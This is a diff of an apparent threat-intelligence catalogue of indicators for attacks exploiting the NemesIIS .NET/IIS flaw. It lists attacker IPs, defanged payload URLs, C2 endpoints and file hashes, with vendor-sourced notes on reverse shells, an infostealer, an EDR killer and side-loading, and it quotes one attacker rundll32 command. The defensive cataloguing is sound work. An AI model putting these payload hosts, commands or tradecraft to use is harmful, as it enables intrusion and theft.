 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: mining_pool; first-hand, confidence medium; Huntress IOC table and CSV (vantage not stated): private pool for a cryptominer, which we read as attacker-run rather than a public pool. Huntress does not say which miner used it. Hosting not stated.
 
 ### `129.226.91[.]205:8081`
 
 type: ip_port
 
-- [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-09; report date 2026-12-12; roles: c2; first-hand, confidence medium; Huntress (victim telemetry, one incident): PowerShell reverse shell endpoint on a domain controller, where the operator then checked SentinelOne rollback snapshot settings, which Huntress calls a common ransomware precursor. Hosting not stated.; SAME-EVENT?: Field Effect (via researchers) (Field Effect relays unnamed researchers in wording that matches this report; very likely the same incident, not a second one)
-- [Field Effect (via researchers)](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: c2; relayed, confidence medium; Field Effect relays unnamed researchers (Update 4 and IOC table; vantage not stated) in wording that matches Huntress's report (our reading): PowerShell reverse shell on a domain controller, where the threat actor "reportedly" checked SentinelOne rollback snapshot settings. Hosting not stated.; SAME-EVENT?: Huntress (Field Effect's relay matches Huntress's report; very likely the same incident, not a second one)
+- [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-09; report date 2026-12-12; roles: c2; first-hand, confidence medium; Huntress (victim telemetry, one incident): PowerShell reverse shell endpoint on a domain controller, where the operator then checked SentinelOne rollback snapshot settings, which Huntress calls a common ransomware precursor. Hosting not stated.; SAME-EVENT?: Field Effect (via researchers) (Field Effect relays unnamed researchers in wording that matches this report; very likely the same incident, not a second one); SAME-EVENT?: Acronis (Acronis lists the same reverse-shell endpoint for `rb.ps1` with no victim or date, so possibly the same incident, our reading)
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: c2; first-hand, confidence medium; Acronis (endpoint telemetry; long tail of smaller operators; no date or host count); IOC table "rb.ps1 reverse shell": a PowerShell reverse shell, `rb.ps1`, connected here. Huntress reports the same endpoint, a shared attacker C2, in one incident on a domain controller; Acronis gives no victim or date to compare, so this may be the same incident (our reading). Hosting not stated.; SAME-EVENT?: Huntress (same reverse-shell endpoint; Acronis gives no victim or date, so possibly the same incident, our reading); SAME-EVENT?: Field Effect (via researchers) (relays the same incident as Huntress)
+- [Field Effect (via researchers)](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: c2; relayed, confidence medium; Field Effect relays unnamed researchers (Update 4 and IOC table; vantage not stated) in wording that matches Huntress's report (our reading): PowerShell reverse shell on a domain controller, where the threat actor "reportedly" checked SentinelOne rollback snapshot settings. Hosting not stated.; SAME-EVENT?: Huntress (Field Effect's relay matches Huntress's report; very likely the same incident, not a second one); SAME-EVENT?: Acronis (Acronis lists the same reverse-shell endpoint for `rb.ps1` with no victim or date, so possibly the same incident, our reading)
 
 ### `132.243.175[.]158:8008`
 
-type: ip_port · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium)
+type: ip_port · clusters: [C-16](clusters/C-16-finalnimagent-payload-server.md) (medium)
 
-- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: payload_host; first-hand, confidence medium; Sophos (customer telemetry; report text): payload source of `certutil` downloads of `finalnimagent.exe` (saved as `iis2.exe`) and of a Base64-encoded file decoded to `conhost.exe`; each command wrote output and errors to files named `o` and `e` in the temporary folder and appended `nemesiis-end` to the output file (the C-07 output wrapper). Field Effect relays this (row `Field Effect (via Sophos)`): one sighting, not two. Hosting not stated.
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: payload_host; first-hand, confidence medium; Sophos (customer telemetry; report text): payload source of `certutil` downloads of `finalnimagent.exe` (saved as `iis2.exe`) and of a Base64-encoded file decoded to `conhost.exe`; each command wrote output and errors to files named `o` and `e` in the temporary folder and appended `nemesiis-end` to the output file (the `NEMESIIS-END` output wrapper). Field Effect relays this (row `Field Effect (via Sophos)`): one sighting, not two. Hosting not stated.
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: payload_host; first-hand, confidence medium; Acronis (endpoint telemetry; long tail, not one of its eight clusters; no date or host count): source of the Nim implant `FinalNimAgent.exe`, saved as `iis2.exe`. Hosting not stated.
 - [Field Effect (via Sophos)](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: payload_host; relayed, confidence medium; Field Effect credits Sophos (IOC table; vantage not stated): payload source. The same table credits Sophos with `certutil.exe` downloading `finalnimagent.exe` and saving it as `iis2.exe`; Field Effect does not say the two rows are one download. Hosting not stated.
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: payload_host; first-hand, confidence medium; Huntress IOC CSV, no description (vantage not stated); the report's IOC table shows it serving `FinalNimAgent.exe`. Hosting not stated.
 
 ### `134.255.225[.]217:8082`
 
-type: ip_port · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (low)
+type: ip_port · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (high)
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: payload_host; first-hand, confidence medium; Huntress IOC CSV, no description (vantage not stated); the report's IOC table shows it serving `netsrv.exe` and `tesst.json`. Hosting not stated.
+
+### `141.95.72[.]59:443`
+
+type: ip_port · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (low) · ⚠ Do not block
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: other; first-hand, confidence medium; Acronis (endpoint telemetry; IOC table "netsvc.exe connections"): one of three hosts the netsrv payload `netsvc.exe` connected to on port 443. Acronis gives no role and says only that the setup resembles a miner installation; it may be a mining pool, public or private (our reading). No attacker role stated, so not marked for blocking. Hosting not stated.
+
+### `144.31.6[.]10:7444`
+
+type: ip_port · clusters: [C-14](clusters/C-14-filebin-infostealer.md) (medium)
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: c2; first-hand, confidence medium; Acronis (endpoint telemetry and script analysis; Acronis clustering confidence high; ours: medium); IOC table "stealer C2": C2 in the infostealer's plaintext configuration, written `hxxp://144.31.6[.]10:7444`, with a 30-second beacon; its `/commands` endpoint lets the operator send a file (PowerShell, VBScript or JScript, batch, MSI, HTA or executable) that the script writes to disk and runs hidden. Several servers kept beaconing for more than 16 hours; Acronis saw no second stage delivered on the servers it examined. Hosting not stated.
 
 ### `149.56.17[.]168:8384`
 
 type: ip_port
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: payload_host; first-hand, confidence medium; Huntress IOC table and CSV (vantage not stated): host serving `Administrator_svc.ps1`, `recovery-stage.ps1` and `EfsRuntime.cs.gz` under one `/t/<64-hex token>/` path; the CSV also lists `/u/` result and status URLs on it. Hosting not stated.
+
+### `15.235.234[.]199:443`
+
+type: ip_port · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (low) · ⚠ Do not block
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: other; first-hand, confidence medium; Acronis (endpoint telemetry; IOC table "netsvc.exe connections"): one of three hosts the netsrv payload `netsvc.exe` connected to on port 443. Acronis gives no role and says only that the setup resembles a miner installation; it may be a mining pool, public or private (our reading). No attacker role stated, so not marked for blocking. Hosting not stated.
+
+### `172.245.80[.]44:443`
+
+type: ip_port · clusters: [C-11](clusters/C-11-nms-cloud-credential-collector.md) (medium)
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: c2; first-hand, confidence medium; Acronis (endpoint telemetry, one Asia-Pacific server; IOC table "C2 after the PsRun loader"): five minutes after the nms recon, the same session ran `rundll32 C:\Windows\Temp\ps_7194d050.dat,PsRun`, after which PowerShell connected here. Hosting not stated.; first seen 2026-12-10
 
 ### `180.71.194[.]241:1999`
 
@@ -1019,14 +1143,14 @@ type: ip_port · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (m
 
 ### `180.71.194[.]241:4999`
 
-type: ip_port · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (medium)
+type: ip_port · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (high)
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: payload_host; first-hand, confidence medium; Huntress IOC CSV, no description (vantage not stated); the report's IOC table shows it serving the miner batch script `f` at path `/s`. Hosting not stated.
 - [Field Effect (via Arctic Wolf and Elastic)](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-11; report date 2026-12-11; roles: payload_host; relayed, confidence medium; Field Effect relays Arctic Wolf and Elastic (vantage not stated): the address serves payloads under `/s` on ports 4999, 5999 and 9999. Hosting not stated.
 
 ### `180.71.194[.]241:5999`
 
-type: ip_port · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (medium)
+type: ip_port · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (high)
 
 - [Field Effect (via Arctic Wolf and Elastic)](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-11; report date 2026-12-11; roles: payload_host; relayed, confidence medium; Field Effect relays Arctic Wolf and Elastic (vantage not stated): the address serves payloads under `/s` on ports 4999, 5999 and 9999. Hosting not stated.
 
@@ -1044,7 +1168,7 @@ type: ip_port
 
 ### `38.242.137[.]130:7000`
 
-type: ip_port · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (low)
+type: ip_port · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (high)
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: payload_host; first-hand, confidence medium; Huntress IOC CSV, no description (vantage not stated); the report's IOC table shows it serving `netsrv.exe`. Hosting not stated.
 
@@ -1053,6 +1177,13 @@ type: ip_port · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (l
 type: ip_port · clusters: [C-09](clusters/C-09-cobalt-strike-swagger-beacon.md) (medium)
 
 - [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: c2; first-hand, confidence medium; Rapid7 beacon configuration (sample analysis): Cobalt Strike 4.4 `windows-beacon_http-reverse_http` C2, given as `Server` 38.33.137[.]165 and `Port` 21053 in separate fields (joined by us). Hosting not stated.
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: c2; first-hand, confidence medium; Acronis (endpoint telemetry; IOC table "Cobalt Strike C2", listed without credit): the beacon of the Validate operation calls back here; only a few servers produced live beacons from `powershell.exe`, all between 12:18 and 16:01 UTC on 2026-12-09. Rapid7 lists the same C2 from its own telemetry. Hosting not stated.
+
+### `38.76.210[.]37:4434`
+
+type: ip_port
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: c2; first-hand, confidence medium; Acronis (endpoint telemetry; long tail of smaller operators; no date or host count); IOC table "WDSEnum side-load C2". Hosting not stated.
 
 ### `45.248.9[.]172:8518`
 
@@ -1062,7 +1193,7 @@ type: ip_port
 
 ### `59.96.60[.]100:6767`
 
-type: ip_port · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (medium)
+type: ip_port · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (high)
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: payload_host; first-hand, confidence medium; Huntress IOC CSV, no description (vantage not stated); the report's IOC table shows it serving the miner batch script `f` at path `/f`. Hosting not stated.
 
@@ -1076,7 +1207,7 @@ type: sha256
 
 ### `0d3f761873a729132988c52770e8aa379724e582bf37fc917c07e05bed1a7fa3`
 
-type: sha256 · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (low)
+type: sha256 · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (high)
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: payload; first-hand, confidence high; Huntress IOC table and CSV (vantage not stated): `tesst.json` miner configuration served from hxxp://134.255.225[.]217:8082/get/IQUdpHFmpA/tesst.json.
 
@@ -1094,28 +1225,43 @@ type: sha256
 
 ### `29034afdc04c9ba19b0c14c4f62ac3adecebd161366f4dcb511f170b47bc4faa`
 
-type: sha256 · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (low)
+type: sha256 · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (high)
 
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: payload; first-hand, confidence high; Acronis IOC table: "netsvc.exe (second build)". Huntress lists the same hash served as `netsrv.exe` from 38.242.137[.]130:7000.; VARIANT: SHA-256 30f1d6969e87afd2412be26dcd1bf2327345a76f718c40bddd5691f6123d28a2 is the other build of `netsvc.exe` (Acronis)
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: miner; first-hand, confidence high; Huntress IOC table and CSV (vantage not stated): file served as `netsrv.exe` from hxxp://38.242.137[.]130:7000/get/J4I2BWp1pD/netsrv.exe. It differs from the `netsrv.exe` served from 134.255.225[.]217:8082 (SHA-256 30f1d6969e87afd2412be26dcd1bf2327345a76f718c40bddd5691f6123d28a2).; VARIANT: SHA-256 30f1d6969e87afd2412be26dcd1bf2327345a76f718c40bddd5691f6123d28a2 is also served as `netsrv.exe` (Huntress, from 134.255.225[.]217:8082); likely another build of the same miner, not stated by Huntress
 
 ### `30f1d6969e87afd2412be26dcd1bf2327345a76f718c40bddd5691f6123d28a2`
 
-type: sha256 · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (low)
+type: sha256 · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (high)
 
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: payload; first-hand, confidence high; Acronis IOC table: "netsvc.exe", the netsrv payload (not identified by Acronis). Huntress lists the same hash served as `netsrv.exe` from 134.255.225[.]217:8082.; VARIANT: SHA-256 29034afdc04c9ba19b0c14c4f62ac3adecebd161366f4dcb511f170b47bc4faa is "netsvc.exe (second build)" (Acronis)
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: miner; first-hand, confidence high; Huntress IOC table and CSV (vantage not stated): file served as `netsrv.exe` from hxxp://134.255.225[.]217:8082/get/uicaNWXeUJ/netsrv.exe. It differs from the `netsrv.exe` served from 38.242.137[.]130:7000 (SHA-256 29034afdc04c9ba19b0c14c4f62ac3adecebd161366f4dcb511f170b47bc4faa).; VARIANT: SHA-256 29034afdc04c9ba19b0c14c4f62ac3adecebd161366f4dcb511f170b47bc4faa is also served as `netsrv.exe` (Huntress, from 38.242.137[.]130:7000); likely another build of the same miner, not stated by Huntress
 
 ### `3759c83512fb5e5012177285393a5ddcc3b221ca426373da997d5dd7dc029adb`
 
-type: sha256 · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (medium)
+type: sha256 · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (high)
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: loader; first-hand, confidence high; Huntress IOC table and CSV (vantage not stated): batch script `f` that installs the `netsrv` miner and its `tesst.json` config; served from hxxp://180.71.194[.]241:4999/s and hxxp://59.96.60[.]100:6767/f.
+
+### `42f6ad2519861fa5a4b95ec8bebc6f37c600c6f68acccb1410e0becf990603c7`
+
+type: sha256 · clusters: [C-10](clusters/C-10-winwatchdog-edr-killer.md) (high)
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: loader; first-hand, confidence high; Acronis IOC table (sample analysis): "decrypted second stage (memory_loader.dll), tmp<hex>.tmp", run with `rundll32` and the export `DWriteCreateFactory`; it carries a hex-encoded PE that Acronis says "appears to be" the EDR killer, mapped and started in memory, so the killer would never exist as a file on disk.
 
 ### `49802358d111c1e28a9919f50cc3e42f146381ec27bf3135c32035866ff3f377`
 
 type: sha256 · clusters: [C-09](clusters/C-09-cobalt-strike-swagger-beacon.md) (medium)
 
-- [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: loader; first-hand, confidence high; Rapid7 (sample analysis): hash of `Wmdrb`, the obfuscated PowerShell loader fetched from hxxp://38.33.137[.]165:30858/Wmdrb, which runs a shellcode runner that injects the C-09 Cobalt Strike beacon.; SAME-EVENT?: Sophos (Sophos's IOC CSV of 2026-12-11 lists the same value with no date or activity, very likely copied from this list, our reading)
+- [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: loader; first-hand, confidence high; Rapid7 (sample analysis): hash of `Wmdrb`, the obfuscated PowerShell loader fetched from hxxp://38.33.137[.]165:30858/Wmdrb, which runs a shellcode runner that injects the C-09 Cobalt Strike beacon.; SAME-EVENT?: Sophos (Sophos's IOC CSV of 2026-12-11 lists the same value with no date or activity, very likely copied from this list, our reading); SAME-EVENT?: Acronis (via Rapid7) (Acronis repeats this value after crediting Rapid7, our reading, so not a second sighting)
+- [Acronis (via Rapid7)](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: loader; relayed, confidence medium; Acronis IOC table: "Wmdrb loader (per Rapid7)", the loader fetched from hxxp://38.33.137[.]165:30858/Wmdrb; Acronis credits the hash to Rapid7.; SAME-EVENT?: Rapid7 (Acronis relays Rapid7's beacon analysis, crediting it for the payload, our reading, so the same sample and sightings)
 - [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: loader; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): the SHA-256 of `Wmdrb`, the C-09 loader, as Rapid7 published it on 2026-12-09. Whether Sophos saw it in its own telemetry is unknown (our reading: possibly copied from Rapid7, so not counted as independent).; SAME-EVENT?: Rapid7 (very likely a copy of Rapid7's 2026-12-09 list, our reading, so the same sightings)
+
+### `5ab36c116767eaae53a466fbc2dae7cfd608ed77721f65e83312037fbd57c946`
+
+type: sha256 · ⚠ Do not block
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: tool; first-hand, confidence low; Acronis IOC table (sandbox detonation and victim telemetry): "dropped driver, Lenovo BootRepair.sys (per public reporting)", written `5ab36c11...c946` in the text, whose device object lets any user terminate arbitrary processes; dropped by the WinWatchdog EDR killer. A signed vendor driver (our reading): a match shows the driver, not WinWatchdog (C-10); so generic: part of C-10, left untagged.
 
 ### `5ca0e85ccae777ee3e0ffcf3588bc7fe03229753f4e9e49331426ef7a28c1257`
 
@@ -1125,8 +1271,9 @@ type: sha256 · clusters: [C-04](clusters/C-04-nukerat-oss-bucket.md) (medium)
 
 ### `64e12790ce9c2034a88f5ab07bbce5ff7f44a0709e06b908a52df239b0ab8cdb`
 
-type: sha256
+type: sha256 · clusters: [C-10](clusters/C-10-winwatchdog-edr-killer.md) (high)
 
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: loader; first-hand, confidence high; Acronis IOC table (sample analysis): "WINMM.dll (loader)", the unsigned 64-bit MinGW DLL the signed `zoom.exe` side-loads; its compile timestamp is forged to September 2021, it exports only `timeBeginPeriod`, `timeEndPeriod` and `timeGetTime`, copies itself, `zoom.exe` and the encrypted payload to `%APPDATA%`, registers two scheduled tasks and decrypts the second stage. Acronis says published FudCrypt YARA rules do not match it. Field Effect lists the same hash.
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: loader; first-hand, confidence high; Field Effect (sample analysis, Variant E): the unsigned `WINMM.dll` from `avkiller_2d.zip` that the signed `zoom.exe` side-loads.
 
 ### `651c19579d6448c72974c71e595fd5053e633a4fbd2cf03d8f6eb1814c51cc08`
@@ -1141,6 +1288,12 @@ type: sha256
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-11; report date 2026-12-12; roles: payload; first-hand, confidence high; Huntress IOC CSV (added 2026-12-11, not in the report; vantage not stated): `nms_stage.exe`. Per the CSV its C2 is 194.36.178[.]241 (including `ftp://194.36.178[.]241/upsupx3.txt`) and 193.239.166[.]54:81.
 
+### `70845295fef0c8939d1e3ee5700558f5a941b4fb680a1b899063cb0a26904f64`
+
+type: sha256 · ⚠ Do not block
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: tool; first-hand, confidence low; Acronis IOC table (sandbox detonation and victim telemetry): "dropped driver (BYOVD candidate)", one of three randomly named drivers the WinWatchdog EDR killer drops into the temp folder; the sandbox flagged the drivers as known vulnerable drivers that attackers load to act from the kernel. Our reading: a vulnerable driver is signed vendor software, so a match shows the driver, not WinWatchdog (C-10), and a block could break the vendor's software; so generic: part of C-10, left untagged.
+
 ### `79b3b8b1760bb33a4040d6c4c7d23937492cc8805c0ed0d65bd0e942ebfe633d`
 
 type: sha256 · clusters: [C-01](clusters/C-01-sorry-loader-kit.md) (high)
@@ -1149,13 +1302,13 @@ type: sha256 · clusters: [C-01](clusters/C-01-sorry-loader-kit.md) (high)
 
 ### `7ae476e5512cfc5a1b8e43047ffd4e9d04b0e5d4ba80db5e1c0f3c99f655ebfe`
 
-type: sha256 · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium)
+type: sha256 · clusters: [C-16](clusters/C-16-finalnimagent-payload-server.md) (medium)
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: payload; first-hand, confidence high; Huntress IOC table and CSV (vantage not stated): `FinalNimAgent.exe`, served from hxxp://132.243.175[.]158:8008/FinalNimAgent.exe; Huntress gives no further description.
 
 ### `802d0178d4577b71094561bf590cb682c0fb4fcb8d5797e6ad4c2ade4f23edb9`
 
-type: sha256 · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium)
+type: sha256 · clusters: [C-15](clusters/C-15-1ps1-python-loader.md) (medium)
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-11; report date 2026-12-12; roles: payload; first-hand, confidence high; Huntress IOC CSV (added 2026-12-11, not in the report; vantage not stated): `1.ps1`, from 45.86.68[.]64.
 
@@ -1184,11 +1337,18 @@ type: sha256 · clusters: [C-05](clusters/C-05-tdgate-rust-tunnel-miner.md) (hig
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: loader; first-hand, confidence high; Field Effect (sample analysis): the Variant D loader script `x`, retrieved from 149.104.111[.]71 and examined without running it.
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: loader; first-hand, confidence high; Huntress IOC table and CSV (vantage not stated): script `x`, which downloads `nw.exe`; served from hxxp://149.104.111[.]71/x.
 
+### `958313a5d79f9746dfc993f86b27f14a5b1afde8828c4ce6b1a250317eb2a93e`
+
+type: sha256 · clusters: [C-10](clusters/C-10-winwatchdog-edr-killer.md) (high)
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: payload; first-hand, confidence high; Acronis IOC table (sample analysis): "winsvc.exe / v8agent.exe", the WinWatchdog implant, which beacons to 179.43.175[.]22 on port 443; Acronis had added it to its file-reputation blocklist by 05:35 UTC on 2026-12-10. Sophos lists a SHA-1 of `v8agent.exe` (`a6fb3861…`); the hash types differ, so the two cannot be compared.
+
 ### `9783cdd475c54ec21a035b5035c80329fa14be830c71c7c133de06ed98ad86d8`
 
 type: sha256 · ⚠ Do not block
 
-- [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: tool; first-hand, confidence low; Field Effect (sample analysis, Variant E): `zoom.exe` from `avkiller_2d.zip`, carrying a signature issued to Zoom Video Communications. A legitimate signed binary abused for side-loading: a match shows this Zoom build, not malice.
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: tool; first-hand, confidence low; Acronis IOC table ("SHA-256 (not malicious)", sample analysis): genuine Zoom-signed `zoom.exe` in the WinWatchdog package, which Acronis identifies as `ZoomOutlookMAPI64.exe` 6.2.10, validly signed in November 2024; Acronis says "detect by path, do not block". It also appears in Google Threat Intelligence graphs of GCleaner, Dridex and DarkGate cases and in Ctrl-Alt-Intel's list of FudCrypt builds as FudCrypt's Zoom template, so the binary alone is a weak signal. Legitimate signed software: part of C-10, left untagged.
+- [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: tool; first-hand, confidence low; Field Effect (sample analysis, Variant E): `zoom.exe` from `avkiller_2d.zip`, carrying a signature issued to Zoom Video Communications. A legitimate signed binary abused for side-loading: a match shows this Zoom build, not malice. Part of the WinWatchdog activity (C-10), left untagged.
 
 ### `99d8cac47b4375cc521d625fdbb3ef80dd735fb0b698c79b5d43dac1fb974820`
 
@@ -1214,10 +1374,17 @@ type: sha256
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: payload; first-hand, confidence high; Huntress IOC table and CSV (vantage not stated): `svchost malware`. Huntress does not say whether this is the Rust Stratum relay at `C:\Windows\Temp\svchost.exe` or the `svchost.exe` on the NukeRAT delivery bucket (C-04), so it is left unclustered.
 
+### `a7692814db37ec6303d619f95f42d0448986cd588cd896613f4cc2111a983e53`
+
+type: sha256 · clusters: [C-14](clusters/C-14-filebin-infostealer.md) (medium)
+
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: payload; first-hand, confidence high; Acronis IOC table ("p.ps1 build", sample analysis): the infostealer script, a consumer stealer whose modules target passwords, cookies, autofill data, payment cards, crypto wallets, sessions, VPN and two-factor data, Discord and Roblox; it carries token-theft and SilentCleanup UAC-bypass elevation methods that need administrator rights. Run as the app pool's account, it can collect only that account's data.
+
 ### `a976f0d51770b827dc18a34203d5553d09c95834183e8a614b648ce5f8963e01`
 
-type: sha256
+type: sha256 · clusters: [C-10](clusters/C-10-winwatchdog-edr-killer.md) (high)
 
+- [Acronis](https://www.acronis.com/en/tru/posts/nemesiis-48-hours-in-who-is-exploiting-cve-2026-142748-and-what-they-want/); first reported 2026-12-10; report date 2026-12-10; roles: payload; first-hand, confidence high; Acronis IOC table (sample analysis): "config_oegzvp.tmp (encrypted second stage)", 1,629,200 bytes with entropy 8.0, which `WINMM.dll` decrypts into a 1,629,184-byte DLL named `tmp<hex>.tmp` in the temp folder. Field Effect lists the same hash.
